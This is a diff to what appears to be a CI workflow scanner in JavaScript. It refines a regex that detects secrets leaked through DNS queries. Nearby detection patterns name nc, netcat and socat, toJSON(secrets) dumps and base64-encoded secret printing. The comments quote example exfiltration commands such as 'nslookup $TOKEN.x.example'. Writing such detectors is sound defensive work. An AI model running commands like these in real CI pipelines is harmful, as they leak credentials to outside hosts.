@@ -237,8 +237,9 @@ const UNSUPPORTED_TEXT = {
     secretToSocket: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`${CI_SECRET}${CMD}${PIPE}(nc|ncat|netcat|socat|telnet)\b`))),
     // Every secret of the workflow at once: ${{ toJSON(secrets) }}.
     secretsDump: /\$\{\{(?:(?!\}\})[\s\S]){0,200}\btojson\(\s*secrets\s*\)|\$\{\{\s*secrets\s*\}\}/,
-    // A secret in a DNS query name: nslookup $TOKEN.x.example, dig ${{ secrets.NPM_TOKEN }}.x.example.
-    dnsExfiltration: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`(?<![\w./-])(nslookup|dig|drill|resolve-dnsname)\b${CMD}${CI_SECRET}`))),
+    // A secret in a DNS query name: nslookup $TOKEN.x.example, /usr/bin/dig ${{ secrets.NPM_TOKEN }}.x.example.
+    // The command stands where a command can: not inside a URL (https://x.example/dig?…).
+    dnsExfiltration: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`(?:^|[\s;&|(\x60'"=])(?:(?:\.{0,2}|~)\/(?:[\w.-]+\/)*)?(nslookup|dig|drill|resolve-dnsname)\b${CMD}${CI_SECRET}`, "m"))),
     // A secret printed encoded, which gets it past log masking: a step that is only
     // echo ${{ secrets.NPM_TOKEN }} | base64. Kept in a variable ($(printf … | base64) for a
     // Basic auth header), decoded (base64 -d) or written to a file (> key.b64; 2> and >&2 still
